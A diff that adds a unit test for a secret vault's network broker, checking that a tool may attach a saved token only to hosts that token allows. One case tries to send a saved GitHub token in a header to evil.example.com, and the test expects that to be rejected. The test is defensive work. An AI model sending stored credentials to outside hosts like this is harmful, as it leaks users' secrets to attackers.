@@ -205,6 +205,41 @@ describe('secrets in requests', () => {
     expect(init.redirect).toBe('error');
   });
 
+  it('lets a tool use any saved secret, only where that secret allows (hosts: "saved")', async () => {
+    const f = fakeFetch();
+    netBroker._reset({ fetch: f });
+    netBroker.setApprovalPrompt(async () => true);
+    const client = {
+      id: 'curl',
+      name: 'HTTP request builder',
+      builtin: true,
+      permissions: perms({
+        network: { userHosts: true },
+        secrets: [{ id: '*', label: 'Saved secrets', hosts: 'saved' }],
+      }),
+    };
+    expect(client.permissions.secrets[0]).toMatchObject({ id: '*', hosts: [], savedHosts: true });
+    await vault.save({ id: 'gh-token', kind: 'bearer', value: 'ghp_1', hosts: ['https://api.github.com'] });
+    await request(client, {
+      url: 'https://api.github.com/user',
+      headers: { Authorization: 'Bearer {{secret:gh-token}}' },
+    });
+    expect(f.calls[0].init.headers.Authorization).toBe('Bearer ghp_1');
+    await expect(
+      request(client, { url: 'https://evil.example.com/', headers: { A: '{{secret:gh-token}}' } }),
+    ).rejects.toMatchObject({ code: 'secret-host' });
+    // a secret with no "Sent only to" list can't be used this way at all
+    await expect(
+      request(client, { url: 'https://api.example.com/', headers: { A: '{{secret:api-key}}' } }),
+    ).rejects.toMatchObject({ code: 'secret-host', message: expect.stringContaining('Sent only to') });
+    expect(f.calls).toHaveLength(1);
+    // "*" is only allowed with hosts: "saved", and DevHub's own secrets stay out of reach
+    expect(normalizePermissions({ secrets: [{ id: '*', hosts: [] }] }).ok).toBe(false);
+    await expect(
+      request(client, { url: 'https://api.github.com/', headers: { A: '{{secret:devhub-gist-token}}' } }),
+    ).rejects.toMatchObject({ code: 'secret-not-declared' });
+  });
+
   it('logs a secret in the path as its reference, not its value', async () => {
     netBroker._reset({ fetch: fakeFetch() });
     await request(t, 'https://api.example.com/hooks/{{secret:api-key}}');
